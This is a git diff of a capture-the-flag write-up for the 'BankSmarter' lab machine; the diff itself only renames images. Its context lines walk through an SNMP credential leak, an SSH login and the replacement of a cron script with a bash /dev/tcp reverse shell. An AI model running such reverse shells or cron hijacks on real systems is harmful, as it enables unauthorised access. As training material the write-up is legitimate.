@@ -2,7 +2,6 @@
 title: "BankSmarter"
 subtitle: "SNMP leaks a credential, cron runs a script we can replace, a unix socket hands out ronnie's shell, and an SUID wrapper falls to PATH"
 date: 2027-01-01T02:00:00+01:00
-weight: 1
 platform: "HackSmarter"
 os: "Linux"
 difficulty: "Medium"
@@ -52,7 +51,7 @@ iso.3.6.1.2.1.1.5.0 = STRING: "ip-10-1-188-58"
 iso.3.6.1.2.1.1.6.0 = STRING: "\"Indianapolis\""
 ```
 
-![snmpwalk output with the sysContact line highlighted](img-1.png "The SNMP sysContact field holds a name and a password instead of an email address")
+![snmpwalk output with the sysContact line highlighted](img-01.png "The SNMP sysContact field holds a name and a password instead of an email address")
 
 - The `public` community works, and `sysContact` (1.1.4.0) does not hold an email address:
   it holds `Admin Layne.Stanley:5t6^jahTRjab`.
@@ -69,7 +68,7 @@ $ ssh layne.stanley@10.1.253.123
 layne.stanley@10.1.253.123's password: 5t6^jahTRjab
 ```
 
-![ssh layne.stanley@10.1.253.123](img-2.png "Password authentication accepts the credential found over SNMP")
+![ssh layne.stanley@10.1.253.123](img-02.png "Password authentication accepts the credential found over SNMP")
 
 - The password works. First shell on the box: `layne.stanley`. The prompt is a plain
   `-bash-5.2$`, an account with no rc files.
@@ -88,7 +87,7 @@ to write in. Before touching anything we run pspy to see what the box does on it
 2026/11/20 00:33:01 CMD: UID=1002  PID=1539   |
 ```
 
-![pspy showing the cron job and its uid](img-3.png "pspy: the backup script runs every minute as UID 1002")
+![pspy showing the cron job and its uid](img-03.png "pspy: the backup script runs every minute as UID 1002")
 
 ### The cron script
 
@@ -99,7 +98,7 @@ to write in. Before touching anything we run pspy to see what the box does on it
 uid=1002(scott.weiland) gid=1002(scott.weiland) groups=1002(scott.weiland),1003(ronnie.stone),1005(tmuxshare),1006(tmuxusers),1007(tmuxshared),1008(bank-team)
 ```
 
-![id scott.weiland](img-4.png "id scott.weiland: member of ronnie.stone and bank-team")
+![id scott.weiland](img-04.png "id scott.weiland: member of ronnie.stone and bank-team")
 
 - We cannot edit the script in place (it is scott's), but on Linux deleting a file depends
   on the permissions of the directory, not of the file. layne owns the directory, so
@@ -112,7 +111,7 @@ $ echo "bash -i >& /dev/tcp/10.200.123.120/9001 0>&1" > bankSmarter_backup.sh
 $ chmod +x bankSmarter_backup.sh
 ```
 
-![rm and echo of the fake backup script](img-5.png "Deleting the original script and writing the reverse shell under the same name")
+![rm and echo of the fake backup script](img-05.png "Deleting the original script and writing the reverse shell under the same name")
 
 - With a listener up we wait one minute:
 
@@ -126,7 +125,7 @@ bash-5.2$ whoami
 scott.weiland
 ```
 
-![netcat captures the reverse shell, whoami scott.weiland](img-6.png "The listener catches the cron shell: whoami returns scott.weiland")
+![netcat captures the reverse shell, whoami scott.weiland](img-06.png "The listener catches the cron shell: whoami returns scott.weiland")
 
 - We get a shell as `scott.weiland` in a raw socket, so there is no job control and no tty
   (the two bash warnings). That is fine for enumeration.
@@ -139,7 +138,7 @@ scott is in `bank-team`, and that group can reach `/opt/bank`. pspy again:
 2026/11/20 16:55:10 CMD: UID=1003  PID=529    | /usr/bin/python3 /opt/bank/pty_server.py
 ```
 
-![pspy showing pty_server.py as UID 1003](img-7.png "pspy: pty_server.py runs as UID 1003, which is ronnie.stone")
+![pspy showing pty_server.py as UID 1003](img-07.png "pspy: pty_server.py runs as UID 1003, which is ronnie.stone")
 
 ### pty_server.py and the live socket
 
@@ -163,7 +162,7 @@ import os, pty, socket, select, pwd, grp
 SOCKET = "/opt/bank/sockets/live.sock"
 ```
 
-![ls of /opt/bank and the head of pty_server.py](img-8.png "/opt/bank listing and the socket path defined in pty_server.py")
+![ls of /opt/bank and the head of pty_server.py](img-08.png "/opt/bank listing and the socket path defined in pty_server.py")
 
 - `pty_server.py` imports `pty`, `socket`, `select`, `pwd` and `grp`: it opens a
   pseudo-terminal and serves it over a unix socket at `/opt/bank/sockets/live.sock`. Any
@@ -177,7 +176,7 @@ Netid State  Recv-Q Send-Q Local Address:Port                Peer Address:Port
 u_str LISTEN 0      5      /opt/bank/sockets/live.sock 5927   * 0
 ```
 
-![ss -lnx, live.sock highlighted](img-9.png "ss -lnx: live.sock listening in /opt/bank/sockets")
+![ss -lnx, live.sock highlighted](img-09.png "ss -lnx: live.sock listening in /opt/bank/sockets")
 
 - socat is on the box; connect and we are ronnie:
 
